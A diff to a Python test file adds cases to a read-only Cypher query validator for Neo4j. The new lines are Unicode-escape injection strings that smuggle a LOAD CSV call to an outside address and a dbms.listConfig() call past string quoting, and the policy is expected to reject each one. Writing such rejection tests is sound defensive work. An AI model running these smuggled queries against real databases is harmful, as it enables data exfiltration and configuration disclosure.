@@ -61,6 +61,14 @@ class TestPolicy:
         ('MATCH (n) WHERE n.`"` = 1 CALL dbms.killQueries([]) YIELD x WITH n WHERE n.`"` = 1 RETURN n LIMIT 1',
          "CALL is not read-only"),
         ("MATCH (n) RETURN date.apoc.x(1) LIMIT 1", "namespaced functions"),
+        # review of 4c37a8e (critical): Neo4j decodes \u escapes before parsing, so \u0027 ends a string
+        ("MATCH (n:Domain) WITH n, '\\u0027 AS a LOAD CSV FROM \\u0027http://203.0.113.9/x\\u0027 AS l WITH n, "
+         "\\u0027' AS s RETURN n LIMIT 1", "escapes"),
+        ('MATCH (n) WITH n, "\\u0022 AS a CALL dbms.listConfig() YIELD name WITH n, \\u0022" AS s RETURN n LIMIT 1',
+         "escapes"),
+        ("MATCH (n) WITH n, '\\uuu0027' AS s RETURN n LIMIT 1", "escapes"),
+        ("MATCH (n) WITH n, '\\\\\\u0027' AS s RETURN n LIMIT 1", "escapes"),
+        ("MATCH (n) WITH n, '\\U00000027' AS s RETURN n LIMIT 1", "escapes"),
         ("CALL db.labels() YIELD label RETURN label LIMIT 5", "starts with MATCH"),
         ("MATCH (n) WHERE n.name = 'open RETURN n LIMIT 1", "unterminated"),
         ("MATCH (n:`Base) RETURN n LIMIT 1", "unterminated"),
